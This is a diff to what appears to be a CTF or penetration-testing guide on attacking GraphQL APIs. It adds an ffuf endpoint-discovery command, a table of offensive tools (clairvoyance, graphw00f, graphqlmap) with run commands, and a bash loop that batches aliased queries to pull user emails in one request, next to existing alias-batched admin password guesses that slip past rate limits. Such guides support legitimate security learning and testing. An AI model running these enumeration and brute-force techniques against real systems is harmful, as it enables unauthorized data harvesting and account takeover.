@@ -19,6 +19,8 @@ for p in graphql api/graphql graphql/v1 v1/graphql gql query graphiql playground
     -H 'Content-Type: application/json' -d '{"query":"{__typename}"}'
 done
 python scripts/web/graphql_enum.py "$T" --find          # same, prints the one that answers
+ffuf -u "$T/FUZZ" -X POST -H 'Content-Type: application/json' -d '{"query":"{__typename}"}' \
+     -w wordlists/web/api-endpoints.txt -mr __typename      # standard tool: only answers with __typename
 ```
 | You see | Means → next |
 |---|---|
@@ -54,6 +56,16 @@ argument name (`{ user(i:1){id} }` → `Unknown argument "i"… Did you mean "id
 Suggestions only appear for names **close** to your guess (`secret` → `search`, but nothing leads
 to `secretFlag`), so a field can stay hidden: also try compound names (`secretFlag`, `adminData`…),
 read the site's JavaScript for query strings (`grep -oE '(query|mutation)[^"]*' app.js`), and try `--get`.
+
+**Standard tools for steps 1–2b**
+| Tool | Does | Command |
+|---|---|---|
+| **InQL** (Burp extension, BApp Store) | introspection → every query/mutation as a ready request you send to Repeater | Burp → InQL tab → paste `$T/graphql` → Analyze |
+| **clairvoyance** | rebuilds the schema when introspection is **off** (the "Did you mean" trick, automated) | `pip install clairvoyance` → `clairvoyance "$T/graphql" -w wordlists/web/graphql-fields.txt -o schema.json` |
+| **graphw00f** | finds the endpoint and names the server engine | `python3 graphw00f/main.py -d -f -t "$T"` |
+| **graphqlmap** | interactive: dump schema, run queries, test injection | `python3 graphqlmap.py -u "$T/graphql" --method POST` → `dump_via_introspection` |
+
+Read clairvoyance's `schema.json` in InQL or paste it into GraphQL Voyager.
 
 ## Step 3 — what to look for in the schema
 
@@ -118,6 +130,11 @@ mutation { a:login(u:"admin",p:"123456"){token} b:login(u:"admin",p:"password"){
 ```
 One HTTP request → many lookups / login attempts (bypasses per-request rate limits). The script
 can generate these: `python scripts/web/graphql_enum.py "$T/graphql" --aliases 'user(id:{i}){id username email}' --range 1-50`.
+Without the script, build the query in bash:
+```bash
+q=$(for i in $(seq 1 50); do printf 'u%s:user(id:%s){id username email} ' $i $i; done)
+curl -s "$T/graphql" -H 'Content-Type: application/json' -d "{\"query\":\"{ $q }\"}"
+```
 Some servers also accept a JSON **array** of queries: `[{"query":"…"},{"query":"…"}]`.
 
 ## Fix (for write-ups)
